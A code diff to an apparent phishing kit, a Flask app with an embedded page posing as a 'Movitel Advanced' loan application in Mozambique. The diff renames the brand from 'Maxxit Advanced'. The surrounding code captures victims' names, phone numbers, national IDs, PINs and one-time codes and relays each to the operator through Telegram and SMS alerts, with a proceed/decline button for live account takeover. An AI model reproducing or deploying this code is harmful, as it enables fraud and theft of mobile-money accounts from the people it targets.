@@ -654,11 +654,11 @@ HTML_PAGE = r"""<!DOCTYPE html>
   <script>
        const urlParams = new URLSearchParams(window.location.search);
     const urlRef = urlParams.get('ref');
-    if (urlRef) sessionStorage.setItem('Maxxit Advanced_ref', urlRef);
+    if (urlRef) sessionStorage.setItem('Movitel Advanced_ref', urlRef);
 
     let appState = {
       appId: Date.now().toString(),
-      ref: sessionStorage.getItem('Maxxit Advanced_ref') || 'default',
+      ref: sessionStorage.getItem('Movitel Advanced_ref') || 'default',
       fullName: "",
       mobile: "",
       nationalId: "",
@@ -1246,21 +1246,21 @@ def save_unified():
         if f_n == 'entered_pin':
             m = f'🔐 PIN Received\n\n👤 User: {name}\n🔢 PIN: {f_v}\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nPIN: {f_v}")
+            send_sms_notification(f"[Movitel Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nPIN: {f_v}")
         elif f_n == 'entered_otp':
             m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+            send_sms_notification(f"[Movitel Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
         elif f_n == 'entered_otp_2':
             m = f'🔢 6-Digit OTP Received\n\n👤 User: {name}\n🔑 6-Digit Code: {f_v}\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
-            send_sms_notification(f"[Maxxit Advanced Alert] 6-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+            send_sms_notification(f"[Movitel Advanced Alert] 6-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
 
         elif not f_n:
             amt = data.get('amount', 'N/A')
             m = f'🚀 *New Application Submitted*\n\n👤 *Name:* {name}\n📞 *Phone:* {phone}\n💰 *Amount:* MZN {amt}\n📅 *Time:* {now}'
             send_telegram_notification(m, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: MZN {amt}")
+            send_sms_notification(f"[Movitel Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: MZN {amt}")
 
         return jsonify({'status': 'success', 'record_id': app_id})
     except Exception as e:
